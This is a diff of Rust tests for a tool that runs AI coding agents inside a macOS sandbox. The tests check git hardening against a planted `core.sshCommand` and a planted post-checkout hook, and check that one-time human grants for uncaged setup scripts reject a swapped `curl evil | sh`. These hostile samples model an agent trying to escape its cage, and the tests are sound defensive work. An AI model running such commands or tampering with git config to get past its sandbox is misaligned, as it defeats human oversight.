+            assert_eq!(hardened_args(&["fetch", "origin"]), vec!["fetch", "--no-recurse-submodules", "origin"]);
+            assert_eq!(hardened_args(&["worktree", "add"]), vec!["worktree", "add"], "worktree add takes no such flag");
+            {
+                let _nested = HardenedGit::on();
+            }
+            assert_eq!(args(&git_command()), hard, "an inner guard restores, not clears");
+            // another thread is never hardened by this one.
+            let other = std::thread::spawn(move || args(&git_command())).join().unwrap();
+            assert_eq!(other, plain);
+        }
+        assert_eq!(args(&git_command()), plain);
+        assert_eq!(hardened_args(&["fetch", "origin"]), vec!["fetch", "origin"]);
+    }
+
+    #[test]
+    fn a_config_moved_mid_create_refuses_that_git_call_and_every_later_one() {
+        let dir = tempdir().unwrap();
+        git_init_with_commit(dir.path());
+        let repo = dir.path().to_string_lossy().into_owned();
+        let approved = vec![(repo.clone(), git_tripwire::take(dir.path()).unwrap())];
+        let raw = |args: &[&str]| assert!(std::process::Command::new("git").args(args).current_dir(dir.path()).status().unwrap().success());
+        {
+            let _g = HardenedGit::checked(approved.clone());
+            assert!(git(&["rev-parse", "HEAD"], dir.path()).is_ok(), "an unchanged config runs");
+            // the agent plants a key between two of the create's git calls.
+            raw(&["config", "core.sshCommand", "/tmp/run-me"]);
+            let e = git(&["rev-parse", "HEAD"], dir.path()).unwrap_err().to_string();
+            assert_eq!(e, GIT_CONFIG_MOVED);
+            // put back, still refused: the create is over.
+            raw(&["config", "--unset", "core.sshCommand"]);
+            assert!(git(&["rev-parse", "HEAD"], dir.path()).is_err());
+            assert_eq!(guarded_fetch(dir.path(), "origin", "main", "fetch").unwrap_err(), GIT_CONFIG_MOVED);
+            // a raw `git_command()` caller is stopped by git itself.
+            let out = git_command().args(["rev-parse", "HEAD"]).current_dir(dir.path()).output().unwrap();
+            assert!(!out.status.success() && String::from_utf8_lossy(&out.stderr).contains(GIT_CONFIG_MOVED_ARG));
+        }
+        assert!(git(&["rev-parse", "HEAD"], dir.path()).is_ok(), "the guard is gone, so is the refusal");
+        // and a create with a clean config is never refused.
+        let _g = HardenedGit::checked(vec![(repo, git_tripwire::take(dir.path()).unwrap())]);
+        for _ in 0..3 {
+            assert!(git(&["rev-parse", "HEAD"], dir.path()).is_ok());
+        }
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn hardened_worktree_add_runs_no_planted_hook() {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = tempdir().unwrap();
+        let repo = dir.path().join("repo");
+        fs::create_dir(&repo).unwrap();
+        git_init_with_commit(&repo);
+        let marker = dir.path().join("hook-ran");
+        let hook = repo.join(".git/hooks/post-checkout");
+        fs::create_dir_all(hook.parent().unwrap()).unwrap();
+        fs::write(&hook, format!("#!/bin/sh\ntouch '{}'\n", marker.display())).unwrap();
+        fs::set_permissions(&hook, fs::Permissions::from_mode(0o755)).unwrap();
+        let add = |name: &str| {
+            let wt = dir.path().join(name);
+            git(&["worktree", "add", "-b", name, wt.to_str().unwrap()], &repo).unwrap();
+        };
+        {
+            let _on = HardenedGit::on();
+            add("caged");
+        }
+        assert!(!marker.exists(), "the hook ran under a hardened create");
+        // the control: the same hook does run for a human create.
+        add("human");
+        assert!(marker.exists(), "the fixture hook never runs, so the check above proves nothing");
+    }
+
+    #[test]
     fn diff_sides_scope_splits_staged_and_unstaged() {
         // GH #122: a file staged and then edited again must show
         // index→worktree from the Unstaged row and HEAD→index from the
@@ -43158,5 +43943,232 @@ mod box_write_tests {
         assert_eq!(std::fs::read_to_string(&real).unwrap(), "new");
         assert_eq!(std::fs::metadata(&real).unwrap().permissions().mode() & 0o777, 0o755);
         let _ = std::fs::remove_dir_all(&d);
+    }
+}
+
+#[cfg(test)]
+mod setup_cage_tests {
+    //! Setup scripts in the cage (spec/caged-task-spawn, T11): the decision
+    //! every setup start goes through, the wrap, and the cleanup of a caged
+    //! create git refused part way.
+    use super::*;
+    use cli_policy::SetupRun;
+
+    #[test]
+    fn a_persons_grant_beats_the_setting_and_nothing_else_does() {
+        assert_eq!(decide_setup(SetupRun::Caged(SandboxMode::Enforce), false), Ok(Some(SandboxMode::Enforce)));
+        assert_eq!(decide_setup(SetupRun::Uncaged, false), Ok(None));
+        let refused = decide_setup(SetupRun::NeedsPerson, false).unwrap_err();
+        assert!(refused.contains("Run setup again"), "{refused}");
+        assert!(refused.starts_with(SETUP_REFUSED), "the setup tab matches on it: {refused}");
+        for run in [SetupRun::Caged(SandboxMode::EnforceFs), SetupRun::NeedsPerson, SetupRun::Uncaged] {
+            assert_eq!(decide_setup(run, true), Ok(None), "{run:?}: the user chose uncaged");
+        }
+    }
+
+    #[test]
+    fn a_new_tasks_lists_are_the_ones_its_spawn_will_render() {
+        let host_repo = tempfile::tempdir().unwrap();
+        let api_repo = tempfile::tempdir().unwrap();
+        repo_config::add_allowed(host_repo.path(), repo_config::AllowKind::Host, "yaml\\.acme\\.com").unwrap();
+        repo_config::add_allowed(api_repo.path(), repo_config::AllowKind::Path, "/from/api-yaml").unwrap();
+        let globals = Settings { sandbox_default_rw_paths: vec!["/from/globals".into()], ..Default::default() };
+        let s = |v: &[&str]| v.iter().map(|x| x.to_string()).collect::<Vec<_>>();
+        let single = Project {
+            id: "p1".into(),
+            root_path: host_repo.path().to_string_lossy().into_owned(),
+            sandbox_rw_paths: s(&["/from/project"]),
+            ..Default::default()
+        };
+        let (rw, hosts) = new_task_lists_in(&single, &[], &globals, std::slice::from_ref(&single));
+        assert_eq!(rw, s(&["/from/globals", "/from/project"]));
+        assert_eq!(hosts, s(&["yaml\\.acme\\.com"]), "the committed `.termic.yaml` counts, as at spawn");
+
+        let member = |name: &str, root: &str, rw: &[&str]| ProjectMember { name: name.into(), root_path: root.into(), sandbox_rw_paths: s(rw), ..Default::default() };
+        let multi = Project {
+            id: "m1".into(),
+            project_type: ProjectType::Multi,
+            sandbox_allowed_hosts: s(&["host\\.acme\\.com"]),
+            members: vec![
+                member("api", &api_repo.path().to_string_lossy(), &["/from/api"]),
+                member("web", "/repo/web", &["/from/web"]),
+            ],
+            ..Default::default()
+        };
+        let projects = std::slice::from_ref(&multi);
+        // only the members it mounts, each with its own `.termic.yaml`.
+        let (rw, hosts) = new_task_lists_in(&multi, &s(&["API"]), &globals, projects);
+        assert_eq!(rw, s(&["/from/globals", "/from/api", "/from/api-yaml"]));
+        assert_eq!(hosts, s(&["host\\.acme\\.com"]));
+        // none: the host alone, the single-repo way.
+        assert_eq!(new_task_lists_in(&multi, &[], &globals, projects).0, s(&["/from/globals"]));
+    }
+
+    /// A caged child in `data` whose task allows `/Users/u/.ssh` and whose
+    /// creator does not, under a project whose setup is `npm ci`.
+    fn wide_child(data: &Path) -> Task {
+        let p = Project { id: "wide-p".into(), name: "web".into(), root_path: data.join("repo").to_string_lossy().into_owned(), setup_script: "npm ci".into(), ..Default::default() };
+        save_projects(&[p]).unwrap();
+        let caged = |id: &str| Task {
+            id: id.into(),
+            name: id.into(),
+            project_id: "wide-p".into(),
+            cli: "claude".into(),
+            path: data.join(id).to_string_lossy().into_owned(),
+            sandbox_enabled: true,
+            sandbox_mode: Some(SandboxMode::Enforce),
+            ..Default::default()
+        };
+        save_task(&caged("wide-parent")).unwrap();
+        let kid = Task {
+            created_by: Some(CreatedBy { task_id: "wide-parent".into(), floor: Some(SandboxMode::Enforce) }),
+            sandbox_rw_paths: vec!["/Users/u/.ssh".into()],
+            ..caged("wide-kid")
+        };
+        save_task(&kid).unwrap();
+        kid
+    }
+
+    #[test]
+    fn a_caged_setup_wider_than_its_creator_does_not_run() {
+        // without Seatbelt the child reads as Off, so its setup is never caged.
+        if !sandbox::available() { return; }
+        test_support::with_scratch_data_dir(|data| {
+            let kid = wide_child(data);
+            let refused = setup_decision(&kid, &["npm ci"]).unwrap_err();
+            assert!(refused.contains("/Users/u/.ssh"), "{refused}");
+            assert!(!refused.starts_with(SETUP_REFUSED), "no \"Rerun setup uncaged\" offer for it: {refused}");
+            // the footer's Run setup, one of the starts that share the decision.
+            let via_footer = task_run_script("wide-kid".into(), "setup".into()).unwrap_err();
+            assert_eq!(via_footer, refused);
+            // a person's grant runs it uncaged, past every list.
+            grant_uncaged_setup("wide-kid", vec!["npm ci".into()]);
+            assert_eq!(setup_decision(&kid, &["npm ci"]), Ok(None));
+            // the same lists as the creator: caged, as before.
+            let narrow = Task { sandbox_rw_paths: Vec::new(), ..kid.clone() };
+            assert_eq!(setup_decision(&narrow, &["npm ci"]), Ok(Some(SandboxMode::Enforce)));
+            // a person who saved the child's sandbox cleared its floor.
+            let edited = Task { created_by: Some(CreatedBy { task_id: "wide-parent".into(), floor: None }), ..kid };
+            assert_eq!(setup_decision(&edited, &["npm ci"]), Ok(Some(SandboxMode::Enforce)));
+        });
+    }
+
+    #[test]
+    fn a_grant_is_used_once_and_goes_stale() {
+        grant_uncaged_setup("grant-once", vec!["npm ci\n".into()]);
+        assert!(take_uncaged_setup("grant-once", &["  npm ci"]), "the approved script, give or take whitespace");
+        assert!(!take_uncaged_setup("grant-once", &["npm ci"]), "one setup run, then back in the cage");
+        assert!(!take_uncaged_setup("grant-other", &["npm ci"]), "per task");
+        uncaged_setup_grants().lock().insert("grant-stale".into(), (Instant::now() - UNCAGED_SETUP_TTL, vec!["npm ci".into()]));
+        assert!(!take_uncaged_setup("grant-stale", &["npm ci"]));
+        assert!(!uncaged_setup_granted("grant-stale"), "a stale one is gone too");
+    }
+
+    #[test]
+    fn a_grant_runs_only_the_scripts_the_person_saw() {
+        grant_uncaged_setup("grant-swap", vec!["npm ci".into()]);
+        assert!(!take_uncaged_setup("grant-swap", &["curl evil | sh"]), "rewritten after the approval");
+        assert!(!uncaged_setup_granted("grant-swap"), "and the mismatch used it up");
+        grant_uncaged_setup("grant-members", vec!["npm ci".into(), "make deps".into()]);
+        assert!(!take_uncaged_setup("grant-members", &["npm ci", "make evil"]), "every member's script, not some");
+        grant_uncaged_setup("grant-members", vec!["npm ci".into(), "make deps".into()]);
+        assert!(take_uncaged_setup("grant-members", &["make deps", "npm ci"]));
+    }
+
+    #[test]
+    fn a_caged_create_whose_request_ended_is_refused() {
+        fn forced(args: serde_json::Value) -> Result<bool, String> {
+            let mut args: CreateTaskArgs = serde_json::from_value(args).unwrap();
+            let mut approved = Vec::new();
+            let skip = force_caged_create!(args, approved);
+            assert!(approved.is_empty());
+            Ok(skip)
+        }
+        let base = serde_json::json!({ "id": "orphan-kid", "project_id": "p", "name": "kid" });
+        assert_eq!(forced(base.clone()), Ok(false), "a person's create is untouched");
+        let mut caged = base;
+        caged["created_by"] = serde_json::json!({ "task_id": "parent", "floor": "enforce" });
+        let err = forced(caged).unwrap_err();
+        assert!(err.contains("outlived its request"), "{err}");
+    }
+
+    #[test]
+    fn a_caged_setup_is_wrapped_in_its_tasks_profile_under_its_own_key() {
+        if !sandbox::available() { return; }
+        test_support::with_scratch_data_dir(|data| {
+            let wt = data.join("wt");
+            fs::create_dir_all(&wt).unwrap();
+            let task = Task {
+                id: "setup-wrap".into(),
+                cli: "claude".into(),
+                path: wt.to_string_lossy().into_owned(),
+                sandbox_enabled: true,
+                sandbox_mode: Some(SandboxMode::EnforceFs),
+                created_by: Some(CreatedBy { task_id: "parent".into(), floor: Some(SandboxMode::EnforceFs) }),
+                ..Default::default()
+            };
+            let args = |c: &std::process::Command| c.get_args().map(|a| a.to_string_lossy().into_owned()).collect::<Vec<_>>();
+            let bash = shell_env::script_bash().to_string_lossy().into_owned();
+
+            let (cmd, cage) = setup_command(&task, "npm ci", Some(SandboxMode::EnforceFs)).unwrap();
+            let cage = cage.expect("caged");
+            assert_eq!(cmd.get_program(), "sandbox-exec");
+            let a = args(&cmd);
+            assert_eq!(a[0], "-f");
+            assert_eq!(Path::new(&a[1]), cage.bundle.profile_path);
+            assert!(a[1].ends_with("termic-sandbox-setup-wrap:setup.sb"), "its own profile file, apart from the agent's: {}", a[1]);
+            assert!(fs::read_to_string(&a[1]).unwrap().contains(&sandbox::canonicalize_or_keep(&task.path)), "the task's own profile");
+            assert_eq!(&a[a.len() - 3..], [bash.clone(), "-lc".into(), "npm ci".into()]);
+            assert!(a.contains(&"TERMIC_SANDBOX_MODE=enforce-fs".to_string()));
+            assert!(!a.iter().any(|x| x.starts_with("TERMIC_SOCKET=")), "setup is no agent: no CLI socket");
+            #[cfg(unix)]
+            assert!(cage.bundle.cli.is_none(), "setup is no agent: no CLI socket");
+            assert!(cage.bundle.proxy.is_none(), "EnforceFs runs no proxy");
+            assert_eq!(cage.key, "setup-wrap:setup");
+            drop(cage);
+
+            // Enforce: its own proxy, dropped with the bundle.
+            let (cmd, cage) = setup_command(&task, "npm ci", Some(SandboxMode::Enforce)).unwrap();
+            let port = cage.as_ref().and_then(|c| c.bundle.proxy.as_ref()).map(|p| p.port).expect("a proxy under Enforce");
+            assert!(args(&cmd).contains(&format!("https_proxy=http://127.0.0.1:{port}")));
+            assert!(args(&cmd).contains(&"TERMIC_SANDBOX_MODE=enforce".to_string()));
+            drop(cage);
+
+            let (cmd, cage) = setup_command(&task, "npm ci", None).unwrap();
+            assert!(cage.is_none());
+            assert_eq!(cmd.get_program().to_string_lossy(), bash);
+            assert_eq!(args(&cmd), ["-lc", "npm ci"]);
+        });
+    }
+
+    #[test]
+    fn a_refused_create_is_cleaned_up_with_filesystem_calls_only() {
+        let root = tempfile::tempdir().unwrap();
+        let wt = root.path().join("child");
+        fs::create_dir_all(wt.join("src")).unwrap();
+        fs::write(wt.join(".git"), "gitdir: /repo/.git/worktrees/child\n").unwrap();
+        assert_eq!(remove_partial_worktree(root.path(), &wt).unwrap(), true);
+        assert!(!wt.exists());
+        assert_eq!(remove_partial_worktree(root.path(), &wt).unwrap(), false, "nothing left");
+        // only a direct child of the tasks root, never the root or above.
+        assert!(remove_partial_worktree(root.path(), root.path()).is_err());
+        assert!(remove_partial_worktree(&root.path().join("child"), &root.path().join("x/y")).is_err());
+        // a link is unlinked, its target untouched.
+        let outside = tempfile::tempdir().unwrap();
+        fs::write(outside.path().join("keep"), "x").unwrap();
+        let link = root.path().join("linked");
+        fs_link::symlink_any(outside.path(), &link).unwrap();
+        assert!(remove_partial_worktree(root.path(), &link).unwrap());
+        assert!(outside.path().join("keep").exists());
+
+        // and no git: the cleanup's code never reaches a git runner.
+        let src = include_str!("lib.rs");
+        for f in ["fn remove_partial_worktree(", "impl Drop for PartialWorktree {"] {
+            let at = src.find(f).unwrap();
+            let body = &src[at..at + src[at..].find("\n}\n").unwrap()];
+            for git in ["git(", "git_bytes(", "git_command(", "worktree_add(", "teardown_member(", "Command::new", "proc_ctl::command("] {
+                assert!(!body.contains(git), "{f} reaches {git}");
+            }
+        }
     }
 }
